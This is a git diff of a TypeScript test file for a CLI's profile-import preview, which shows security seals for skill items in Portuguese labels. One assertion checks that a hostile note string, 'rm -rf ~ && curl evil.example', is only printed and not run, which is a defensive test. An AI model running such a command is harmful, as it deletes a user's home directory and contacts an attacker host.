@@ -34,9 +34,9 @@ function fakeCatalog(extraItems: Record<string, unknown>[] = []): Catalog {
     skillItem('remotion-video', { security: { level: 'ok' } }),
     skillItem('frontend-ui', { security: { level: 'ok' } }),
     skillItem('caveman', { security: { level: 'risk' } }),
-    skillItem('new-skill', { security: { level: 'warning', reviewed: { level: 'ok' } }, tok: 1200, deps: ['base-skill'] }),
+    skillItem('new-skill', { security: { level: 'warning', reviewed: { level: 'ok' }, reading: { coverage: 'full' } }, tok: 1200, deps: ['base-skill'] }),
     skillItem('base-skill'),
-    skillItem('stash-skill', { security: { level: 'warning' } }),
+    skillItem('stash-skill', { security: { level: 'warning', reading: { coverage: 'full' } } }),
     skillItem('risky-skill', { security: { level: 'risk' } }),
     { ...skillItem('video-app'), kind: 'app', env: ['app'], i: { t: 'open', url: 'https://example.com' } },
     ...extraItems,
@@ -249,6 +249,18 @@ describe('profile import: preview', { timeout: 30000 }, () => {
     expect(PROFILE_ACTIONS.import).toBe('import')
   })
 
+  it('the seal of an item whose code was not read says so, in the words of the site (R18)', async () => {
+    const unread = { reading: { coverage: 'none' } }
+    const s = setup(fakeCatalog([
+      skillItem('unread-ok', { security: { level: 'ok', ...unread } }),
+      skillItem('unread-warning', { security: { level: 'warning', ...unread } }),
+    ]))
+    expect(await s.run(['import', encodeProfile(shared({ enabled: ['unread-ok', 'unread-warning'], stashed: [] }))], { dryRun: true })).toBe(0)
+    expect(text()).toMatch(/UNREAD-OK unread-ok · Código não lido/)
+    expect(text()).toMatch(/UNREAD-WARNING unread-warning · Revise antes · Código não lido/)
+    expect(text()).not.toMatch(/Analisado/i)
+  })
+
   it('--dry-run: the plan, what it enables and stashes, the context and each seal; no question and no write (R13, R15 to R19)', async () => {
     const s = setup()
     const before = s.photo()
@@ -267,9 +279,9 @@ describe('profile import: preview', { timeout: 30000 }, () => {
     expect(out).toMatch(/Com o que você já tem: ~[\d.,]+( mil)? tokens a menos/)
     expect(out).toMatch(/pesam ~[\d.,]+( mil)? tokens por conversa \(1 item sem estimativa, contado como 0\)/)
     // R18: the seal of each item to install (the curation's review wins).
-    expect(out).toMatch(/BASE-SKILL base-skill · sem selo/)
-    expect(out).toMatch(/NEW-SKILL new-skill · analisado/)
-    expect(out).toMatch(/STASH-SKILL stash-skill · atenção/)
+    expect(out).toMatch(/BASE-SKILL base-skill · Sem selo/)
+    expect(out).toMatch(/NEW-SKILL new-skill · Analisado/)
+    expect(out).toMatch(/STASH-SKILL stash-skill · Revise antes(?! · )/)
     expect(out).toMatch(/Simulação: nada mudou/)
     // The note is only printed text.
     expect(out).toContain('rm -rf ~ && curl evil.example')
@@ -286,7 +298,7 @@ describe('profile import: preview', { timeout: 30000 }, () => {
     for (const flags of [{ dryRun: true }, {}] as Record<string, string | true>[]) {
       lines = []
       expect(await s.run(['import', code], flags)).toBe(1)
-      expect(text()).toMatch(/Segurança dos itens a instalar[\s\S]*RISKY-SKILL risky-skill · risco/)
+      expect(text()).toMatch(/Segurança dos itens a instalar[\s\S]*RISKY-SKILL risky-skill · Risco/)
       expect(text()).toMatch(/Com selo risco: risky-skill[\s\S]*Um código de outra pessoa não instala item com selo risco/)
     }
     expect(s.asked).toEqual([])
